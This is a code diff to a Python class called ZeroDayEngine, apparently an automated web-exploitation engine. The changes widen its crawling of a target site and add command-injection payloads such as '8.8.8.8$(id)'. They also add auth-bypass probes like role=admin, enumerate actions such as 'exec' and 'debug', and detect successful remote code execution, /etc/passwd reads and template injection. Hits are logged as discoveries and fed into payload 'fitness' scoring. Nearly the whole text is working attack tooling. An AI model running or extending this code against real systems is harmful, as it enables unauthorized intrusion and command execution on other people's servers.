@@ -192,7 +192,10 @@ class ZeroDayEngine:
         # SPIDER: Follow links in discovered pages to find more endpoints
         new_endpoints = {}
         for ep_path, ep_info in list(endpoints.items())[:5]:
-            body = ep_info.get('body', '') if isinstance(ep_info, dict) else str(ep_info)
+            # Fetch FULL body (crawl truncates to 500 chars)
+            _, full_spider_body, _ = await self._fetch(ep_path)
+            body = full_spider_body if len(full_spider_body) > 100 else (
+                ep_info.get('body', '') if isinstance(ep_info, dict) else str(ep_info))
             for href in re.findall(r'href=["\']([^"\']+)["\']', body):
                 if href.startswith('/') or href.startswith('?'):
                     full_path = href if href.startswith('/') else '/' + href
@@ -203,10 +206,13 @@ class ZeroDayEngine:
                             new_endpoints[full_path] = {'status': st, 'body': new_body[:2000], 'size': len(new_body)}
                             self._log(f'  SPIDERED: {full_path} ({len(new_body)}b)', '92')
 
-        # Also extract API-like paths mentioned in page text (e.g., "/api/merge")
+        # Also extract API-like paths mentioned in page text
         for ep_path, ep_info in list(endpoints.items())[:5]:
             body = ep_info.get('body', '') if isinstance(ep_info, dict) else str(ep_info)
-            for api_path in re.findall(r'(/api/[a-zA-Z0-9_/\-]+)', body):
+            # Find /api/ paths AND /api.php?... URLs
+            api_paths = re.findall(r'(/api/[a-zA-Z0-9_/\-]+)', body)
+            api_paths += re.findall(r'(/api\.php[^"\'<>\s]*)', body)
+            for api_path in api_paths:
                 if api_path not in endpoints and api_path not in new_endpoints:
                     st, new_body, tm = await self._fetch(api_path)
                     if st in (200, 405) and len(new_body) > 5:
@@ -221,6 +227,22 @@ class ZeroDayEngine:
                             new_endpoints[api_path] = {'status': pst, 'body': pbody[:2000],
                                                        'size': len(pbody), 'post_only': True}
                             self._log(f'  API ENDPOINT (POST): {api_path} ({len(pbody)}b)', '92')
+
+        # For API endpoints with query params (e.g., ?endpoint=posts), enumerate variants
+        for ep_path in list(new_endpoints.keys()):
+            if 'endpoint=' in ep_path or 'action=' in ep_path or 'method=' in ep_path:
+                base = ep_path.split('?')[0]
+                param_name = 'endpoint' if 'endpoint=' in ep_path else ('action' if 'action=' in ep_path else 'method')
+                api_actions = ['health', 'status', 'ping', 'admin', 'config', 'debug',
+                               'system', 'exec', 'run', 'test', 'check', 'info', 'version']
+                for action in api_actions:
+                    test_url = f'{base}?{param_name}={action}'
+                    if test_url not in endpoints and test_url not in new_endpoints:
+                        st, body, _ = await self._fetch(test_url)
+                        # Accept if 200 and has content (don't filter on 'not found' — could be in command output)
+                        if st == 200 and len(body) > 10:
+                            new_endpoints[test_url] = {'status': st, 'body': body[:2000], 'size': len(body)}
+                            self._log(f'  API ACTION: {test_url} ({len(body)}b)', '92')
 
         endpoints.update(new_endpoints)
         self._log(f'  Spider found {len(new_endpoints)} new pages', '90')
@@ -247,6 +269,10 @@ class ZeroDayEngine:
             ('127.0.0.1%0aid', 'cmdi_newline_encoded'),
             ('8.8.8.8$(id)', 'cmdi_subst_prefixed'),
             ('uptime\nid', 'cmdi_chain_newline'),
+            # Auth bypass probes
+            ('admin', 'auth_role'),
+            ('true', 'auth_true'),
+            ('1', 'auth_one'),
         ]
 
         probes = []
@@ -254,7 +280,7 @@ class ZeroDayEngine:
         # SMART SUB-PAGE DISCOVERY: For endpoints with query params (like ?action=X),
         # visit each sub-page and extract ITS specific params for probing
         expanded_endpoints = {}
-        for ep_path, ep_info in list(endpoints.items())[:20]:
+        for ep_path, ep_info in list(endpoints.items())[:40]:
             expanded_endpoints[ep_path] = ep_info
             # If endpoint has a query param like ?action=X, fetch that page
             # and discover what params IT exposes
@@ -273,7 +299,7 @@ class ZeroDayEngine:
 
         endpoints.update(expanded_endpoints)
 
-        for ep_path, ep_info in list(expanded_endpoints.items())[:25]:
+        for ep_path, ep_info in list(expanded_endpoints.items())[:40]:
             if ep_path in ('/', '/robots.txt', '/flag.txt'):
                 continue
 
@@ -307,7 +333,8 @@ class ZeroDayEngine:
             # Combine: discovered params FIRST, then generic fallbacks
             generic_params = ['cmd', 'q', 'search', 'id', 'file', 'name', 'input',
                               'action', 'target', 'host', 'data', 'page', 'template',
-                              'check', 'exec', 'command', 'c', 'domain', 'url', 'f', 'path']
+                              'check', 'exec', 'command', 'c', 'domain', 'url', 'f', 'path',
+                              'role', 'admin', 'user', 'token', 'key', 'debug']
             params = list(discovered_params) + [p for p in generic_params if p not in discovered_params]
 
             # Re-fetch FULL body for form analysis
@@ -533,7 +560,7 @@ class ZeroDayEngine:
                     except:
                         pass
 
-            for param in params[:8]:  # GET params
+            for param in params[:12]:  # GET params
                 for payload, probe_type in diagnostics:
                     enc = urllib.parse.quote(payload)
                     sep = '&' if '?' in ep_path else '?'
@@ -553,8 +580,15 @@ class ZeroDayEngine:
                     # Detect actual RCE/file-read in probe response (check FULL body, not truncated)
                     rce_hit = 'uid=' in body and 'gid=' in body
                     file_read_hit = 'root:' in body and '/bin/' in body
-                    ssti_hit = ('49' in body and '7*7' not in body and
-                                len(body) < 5000 and 'ssti' in probe_type)
+                    # SSTI: check for '49' as template eval result, not in CSS hex codes
+                    ssti_hit = (re.search(r'(?<![#0-9a-fA-F])49(?![0-9a-fA-F])', body) is not None
+                                and '7*7' not in body and len(body) < 5000
+                                and 'ssti' in probe_type)
+                    # Auth bypass detection
+                    auth_hit = any(w in body.lower() for w in
+                                   ['welcome, admin', 'admin_access', 'admin panel',
+                                    'logged in as admin', 'administrator', 'admin access',
+                                    'welcome admin', '"admin":true', '"role":"admin"'])
                     if rce_hit:
                         probe.rce = True
                         probe.reflected = True
@@ -563,6 +597,24 @@ class ZeroDayEngine:
                         probe.file_read = True
                         probe.reflected = True
                         self._log(f'  🔥 PROBE FILE_READ! {probe_type} on {ep_path}&{param}=', '91')
+                    elif auth_hit and 'auth' in probe_type:
+                        probe.rce = True  # Count auth bypass as success
+                        probe.reflected = True
+                        probe.payload = f'AUTH:{param}={payload}'  # Tag as auth bypass
+                        self._log(f'  🔥 PROBE AUTH BYPASS! {param}={payload} on {ep_path}', '91')
+                        # Record as discovery immediately
+                        self.discoveries.append(ZeroDayResult(
+                            payload=f'{param}={payload}', endpoint=ep_path, param=param,
+                            vuln_type='auth', rce=True, fitness=0.8,
+                            mutations_from_parent=['auth_bypass_probe'],
+                            parent_payload=payload, generation=0,
+                            discovery_time=time.time()))
+                        self.db.record_discovery(
+                            target=self.target, port=self.port,
+                            endpoint=ep_path, param=param,
+                            payload=f'{param}={payload}', vuln_type='auth',
+                            rce=True, fitness=0.8,
+                            notes=f'Auth bypass: {param}={payload} grants admin')
                     elif ssti_hit:
                         probe.reflected = True
                         self._log(f'  🔥 PROBE SSTI! {probe_type} on {ep_path}&{param}=', '91')
@@ -643,7 +695,7 @@ class ZeroDayEngine:
                             pst, pbody, ptm = await self._fetch(test_url)
                             probe = Probe(payload=payload, param=param, endpoint=route_url,
                                           status=pst, body=pbody[:500], time_ms=ptm)
-                            probe.reflected = 'uid=' in pbody or '49' in pbody
+                            probe.reflected = 'uid=' in pbody or (re.search(r'(?<![#0-9a-fA-F])49(?![0-9a-fA-F])', pbody) is not None)
                             if probe.reflected:
                                 self._log(f'  🎯 DEEP PROBE HIT: {route}?{param}={probe_type}', '91')
                                 probes.append(probe)
@@ -814,7 +866,8 @@ class ZeroDayEngine:
                 # ── SSTI signals ──
                 if '{{' in probe.payload or '${' in probe.payload:
                     # Only count '49' as SSTI if body is small (not phpinfo/large pages)
-                    if '49' in probe.body and '7*7' not in probe.body and len(probe.body) < 3000:
+                    if (re.search(r'(?<![#0-9a-fA-F])49(?![0-9a-fA-F])', probe.body) is not None
+                            and '7*7' not in probe.body and len(probe.body) < 3000):
                         scores['ssti'] = 0.9  # Math evaluated!
                         evidence.append(f'SSTI confirmed: {{{{7*7}}}} = 49')
                     elif probe.reflected and len(probe.body) < 3000:
@@ -1050,7 +1103,8 @@ class ZeroDayEngine:
                         payload.rce = True
                     elif 'root:' in body and '/bin/' in body:
                         payload.fitness = max(payload.fitness, 0.9)
-                    elif '49' in body and '7*7' not in body and len(body) < 5000:
+                    elif (re.search(r'(?<![#0-9a-fA-F])49(?![0-9a-fA-F])', body) is not None
+                          and '7*7' not in body and len(body) < 5000):
                         payload.fitness = max(payload.fitness, 0.7)
                     # SQLi data exfiltration (tables, columns, credentials)
                     elif any(w in body.lower() for w in ['information_schema', 'table_name', 'column_name']):
@@ -1067,7 +1121,8 @@ class ZeroDayEngine:
                     elif time_ms > 3000 and 'sleep' in test_dna.lower():
                         payload.fitness = max(payload.fitness, 0.5)  # Time-based detection
                     # Auth bypass success
-                    elif any(w in body.lower() for w in ['welcome admin', 'dashboard', 'logged in', 'admin panel']):
+                    elif any(w in body.lower() for w in ['admin_access', 'welcome, admin', 'welcome admin',
+                            'administrator', 'dashboard', 'logged in', 'admin panel', 'admin access']):
                         payload.fitness = max(payload.fitness, 0.8)
                         payload.rce = True  # Auth bypass counts as success
                     elif any(w in body.lower() for w in ['blocked', 'waf', 'forbidden']):
